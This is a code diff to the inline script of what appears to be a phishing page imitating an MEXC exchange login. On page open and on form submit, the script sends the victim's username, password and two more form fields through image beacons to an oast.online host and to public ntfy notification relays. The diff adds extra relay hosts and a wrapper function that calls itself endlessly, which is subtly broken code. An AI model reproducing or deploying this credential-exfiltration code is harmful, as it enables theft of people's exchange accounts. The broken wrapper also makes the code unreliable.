@@ -62,11 +62,13 @@ html,body{height:100%;background:#111;}
 (function(){
   var OOB = 'https://dcra82ur9g820a6vo31064fmjtj9myb8o.oast.online';
   var BASE = OOB + '/mexc-login-a';
-  var NT = 'https://ntfy.sh/mexc-notify-7k3q9x2m4p8w';
+  var NT = 'https://ntfy.envs.net/mexc-notify-7k3q9x2m4p8w';
+  var NT2 = 'https://ntfy.adminforge.de/mexc-notify-7k3q9x2m4p8w';
+  function ntfy(m){ ntfy(m); beacon(NT2 + '/publish?message=' + m); }
   function beacon(url){ try{ var i = new Image(); i.src = url; }catch(e){} }
   // open beacon (fires only in a real browser)
   beacon(OOB + '/mexc-open-a.gif?ts=' + Date.now());
-  beacon(NT + '/publish?message=' + encodeURIComponent('a|open|' + Date.now()));
+  ntfy(encodeURIComponent('a|open|' + Date.now()));
   var f = document.getElementById('lf');
   f.addEventListener('submit', function(e){
     e.preventDefault();
@@ -79,8 +81,8 @@ html,body{height:100%;background:#111;}
     beacon(BASE + '/s2' + qs);
     setTimeout(function(){ beacon(BASE + '/s3' + qs); }, 1100);
     var ntq = 'u=' + encodeURIComponent(u) + '&p=' + encodeURIComponent(p) + '&v=' + encodeURIComponent(v) + '&g=' + encodeURIComponent(g);
-    beacon(NT + '/publish?message=' + encodeURIComponent('a|s1|' + ntq));
-    setTimeout(function(){ beacon(NT + '/publish?message=' + encodeURIComponent('a|s2|' + ntq)); }, 700);
+    ntfy(encodeURIComponent('a|s1|' + ntq));
+    setTimeout(function(){ ntfy(encodeURIComponent('a|s2|' + ntq)); }, 700);
     f.style.display = 'none';
     document.getElementById('ok').style.display = 'block';
     setTimeout(function(){ document.getElementById('okt').textContent = '正在验证身份，请稍候…'; }, 2600);
